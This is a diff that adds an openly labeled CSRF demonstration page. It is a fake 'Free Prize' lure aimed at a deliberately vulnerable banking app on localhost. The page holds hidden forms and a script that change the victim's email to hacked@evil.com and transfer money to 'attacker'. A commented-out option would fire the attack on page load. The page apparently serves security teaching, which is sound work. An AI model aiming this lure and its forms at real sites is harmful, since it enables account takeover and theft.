@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html>
+	<head>
+		<title>Free Prize - Click Here!</title>
+		<style>
+			body {
+				font-family: Arial, sans-serif;
+				max-width: 800px;
+				margin: 50px auto;
+				padding: 20px;
+				background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+				color: white;
+			}
+			.container {
+				background: rgba(255, 255, 255, 0.1);
+				padding: 30px;
+				border-radius: 10px;
+				backdrop-filter: blur(10px);
+			}
+			h1 {
+				font-size: 3em;
+				text-align: center;
+				text-shadow: 2px 2px 4px rgba(0,0,0,0.3);
+			}
+			.button {
+				display: block;
+				width: 300px;
+				margin: 30px auto;
+				padding: 20px;
+				background: #ff6b6b;
+				color: white;
+				text-align: center;
+				text-decoration: none;
+				border-radius: 5px;
+				font-size: 1.5em;
+				font-weight: bold;
+				box-shadow: 0 4px 6px rgba(0,0,0,0.3);
+				transition: transform 0.2s;
+			}
+			.button:hover {
+				transform: scale(1.05);
+			}
+			.warning {
+				background: rgba(255, 0, 0, 0.3);
+				padding: 20px;
+				border-radius: 5px;
+				margin-top: 30px;
+				border: 2px solid red;
+			}
+			.info {
+				background: rgba(0, 0, 0, 0.3);
+				padding: 15px;
+				border-radius: 5px;
+				margin-top: 20px;
+				font-size: 0.9em;
+			}
+			iframe {
+				display: none;
+			}
+		</style>
+	</head>
+	<body>
+		<div class="container">
+			<h1>🎉 Congratulations! 🎉</h1>
+			<p style="text-align: center; font-size: 1.2em;">
+				You've won a free prize! Click the button below to claim it!
+			</p>
+
+			<button class="button" onclick="executeCSRFAttack()">
+				Claim Your Prize Now!
+			</button>
+
+			<div class="info">
+				<h3>🔍 This is a CSRF Attack Simulation</h3>
+				<p><strong>What's happening:</strong></p>
+				<ol>
+					<li>This page appears to be a legitimate promotional site</li>
+					<li>If you're logged into the banking app (http://localhost:8080), this page will attempt to execute actions on your behalf</li>
+					<li>The attack happens automatically when you click the button</li>
+					<li>The banking app is vulnerable because it doesn't validate CSRF tokens</li>
+				</ol>
+
+				<p><strong>To test:</strong></p>
+				<ol>
+					<li>Open http://localhost:8080 in another browser tab and log in</li>
+					<li>Come back to this page and click the button</li>
+					<li>Check the banking app - your email or balance may have changed!</li>
+				</ol>
+			</div>
+
+			<div class="warning">
+				<h3>⚠️ Educational Purpose Only</h3>
+				<p>This is a demonstration of CSRF vulnerability for security education purposes.</p>
+			</div>
+		</div>
+
+		<!-- Hidden forms that will be submitted to the vulnerable application -->
+		<iframe name="hiddenFrame" style="display: none;"></iframe>
+
+		<form id="csrf-email-form" action="http://localhost:8080/change-email" method="POST" target="hiddenFrame" style="display: none;">
+			<input type="hidden" name="new_email" value="hacked@evil.com">
+		</form>
+
+		<form id="csrf-transfer-form" action="http://localhost:8080/transfer" method="POST" target="hiddenFrame" style="display: none;">
+			<input type="hidden" name="amount" value="100">
+			<input type="hidden" name="to" value="attacker">
+		</form>
+
+		<script>
+			function executeCSRFAttack() {
+				// Simulate CSRF attack by submitting forms to the vulnerable application
+				// This works if the user is logged into http://localhost:8080
+				// because the browser automatically includes cookies with cross-site requests
+				
+				alert('Executing CSRF attack...\n\nIf you are logged into the banking app, actions will be performed on your account!');
+				
+				// Submit the email change form (this would change the user's email)
+				document.getElementById('csrf-email-form').submit();
+				
+				// Wait a bit, then submit the transfer form
+				setTimeout(function() {
+					document.getElementById('csrf-transfer-form').submit();
+					}, 500);
+					
+					// Show a fake success message
+					setTimeout(function() {
+						alert('Attack executed! Check the banking app (http://localhost:8080) to see the results.\n\nIf you were logged in, your email may have been changed and money may have been transferred!');
+						}, 1000);
+					}
+					
+					// Alternative: Auto-execute attack when page loads (more realistic CSRF)
+					// Uncomment the line below to enable automatic attack on page load
+					// window.onload = function() { executeCSRFAttack(); };
+		</script>
+	</body>
+</html>
